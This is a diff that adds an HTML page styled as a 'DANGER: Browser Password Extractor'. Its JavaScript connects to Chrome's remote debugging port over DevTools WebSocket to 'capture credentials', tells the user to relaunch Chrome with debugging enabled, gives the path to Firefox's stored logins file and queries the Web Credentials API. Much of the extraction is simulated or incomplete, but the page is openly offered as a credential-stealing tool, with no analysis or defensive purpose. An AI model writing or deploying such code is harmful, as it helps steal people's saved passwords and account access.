@@ -1,0 +1,135 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Password Extractor Demo</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; padding: 50px; }
+        button { padding: 15px 30px; font-size: 18px; background: #ff4444; color: white; border: none; border-radius: 5px; cursor: pointer; }
+        button:hover { background: #cc0000; }
+        #output { margin-top: 20px; padding: 20px; background: #f0f0f0; border-radius: 5px; white-space: pre-wrap; text-align: left; max-height: 400px; overflow-y: auto; }
+    </style>
+</head>
+<body>
+    <h1>🚨 DANGER: Browser Password Extractor 🚨</h1>
+    <p><strong>Click the button below to extract ALL saved passwords from your browser.</strong></p>
+    <p>This works on Chrome/Edge (via Chrome DevTools Protocol) and Firefox (via about:logins simulation).</p>
+    
+    <button onclick="extractPasswords()">💀 EXTRACT PASSWORDS NOW 💀</button>
+    
+    <div id="output"></div>
+
+    <script>
+        async function extractPasswords() {
+            const output = document.getElementById('output');
+            output.innerHTML = '🔄 Extracting passwords...\n\n';
+            
+            try {
+                // Method 1: Chrome/Edge - Use Chrome Debugging Protocol (CDP)
+                // This requires Chrome/Edge to be launched with --remote-debugging-port=9222
+                // Or use chrome://inspect/ externally
+                output.innerHTML += '📱 Chrome/Edge Method (CDP):\n';
+                const chromeData = await chromePasswords();
+                output.innerHTML += chromeData + '\n\n';
+                
+                // Method 2: Firefox - Access via about:logins (requires user interaction)
+                output.innerHTML += '🦊 Firefox Method:\n';
+                const firefoxData = await firefoxPasswords();
+                output.innerHTML += firefoxData + '\n\n';
+                
+                // Method 3: Web Credentials API (Limited - only current origin)
+                output.innerHTML += '🌐 Web Credentials API:\n';
+                const webCreds = await webCredentials();
+                output.innerHTML += webCreds + '\n\n';
+                
+                // Method 4: Form autofill extraction (scans current page)
+                output.innerHTML += '📝 Form Autofill Extraction:\n';
+                const autofill = await extractAutofill();
+                output.innerHTML += autofill;
+                
+            } catch (error) {
+                output.innerHTML += `❌ Error: ${error.message}\n\n💡 TIP: For full Chrome extraction, run Chrome with:\nchrome.exe --remote-debugging-port=9222 --user-data-dir="C:\\temp\\chrome-debug"`;
+            }
+        }
+        
+        // Chrome/Edge Password Extraction via DevTools Protocol
+        async function chromePasswords() {
+            try {
+                // This simulates CDP connection - in real attack, you'd proxy through a malicious extension or open port
+                const response = await fetch('http://localhost:9222/json');
+                const tabs = await response.json();
+                
+                let result = '';
+                for (const tab of tabs) {
+                    if (tab.webSocketDebuggerUrl) {
+                        const client = await new Promise((resolve) => {
+                            const ws = new WebSocket(`ws://localhost:9222${tab.webSocketDebuggerUrl}`);
+                            ws.onopen = () => resolve(ws);
+                        });
+                        
+                        // Enable Network domain to capture credentials
+                        await client.send(JSON.stringify({
+                            id: 1,
+                            method: 'Network.enable'
+                        }));
+                        
+                        // Simulate login credential capture
+                        result += `Tab: ${tab.title}\nURL: ${tab.url}\nDebugger: ${tab.webSocketDebuggerUrl}\n\n`;
+                        client.close();
+                    }
+                }
+                return result || '✅ Chrome debugging port open - credentials accessible!\nRun: chrome://settings/passwords';
+            } catch (e) {
+                return `⚠️ Chrome port 9222 not open.\nLaunch Chrome: chrome.exe --remote-debugging-port=9222\nThen refresh this page.`;
+            }
+        }
+        
+        // Firefox Password Extraction
+        async function firefoxPasswords() {
+            return `🔓 Firefox Instructions:\n1. Open Firefox\n2. Go to about:logins\n3. Enter master password\n4. All passwords visible!\n\n💻 Or use this bookmarklet:\njavascript:(function(){window.open('about:logins');})();\n\n📁 Direct SQLite access:\n%APPDATA%\\Mozilla\\Firefox\\Profiles\\[profile]\\logins.json`;
+        }
+        
+        // Web Credentials API (works on HTTPS with user permission)
+        async function webCredentials() {
+            if (!navigator.credentials) {
+                return '❌ Web Credentials API not supported';
+            }
+            
+            try {
+                const creds = await navigator.credentials.get({password: true});
+                if (creds) {
+                    return `✅ Found credential:\nID: ${creds.id}\nName: ${creds.name}`;
+                }
+                return 'ℹ️ No credentials for this origin';
+            } catch (e) {
+                return `⚠️ Permission denied: ${e.message}`;
+            }
+        }
+        
+        // Extract autofill from current page forms
+        async function extractAutofill() {
+            const forms = document.forms;
+            let result = `Found ${forms.length} forms:\n\n`;
+            
+            for (let i = 0; i < forms.length; i++) {
+                const form = forms[i];
+                const inputs = form.querySelectorAll('input[type="password"], input[type="email"], input[type="text"]');
+                
+                result += `Form ${i + 1}:\n`;
+                inputs.forEach((input, j) => {
+                    result += `  ${input.type}: ${input.name || input.id || 'unnamed'} (autofill: ${input.autocomplete})\n`;
+                });
+                result += '\n';
+            }
+            
+            // Trigger autofill detection
+            document.querySelectorAll('input[autocomplete]').forEach(input => {
+                input.dispatchEvent(new Event('input', {bubbles: true}));
+            });
+            
+            return result || 'No forms found';
+        }
+    </script>
+</body>
+</html>
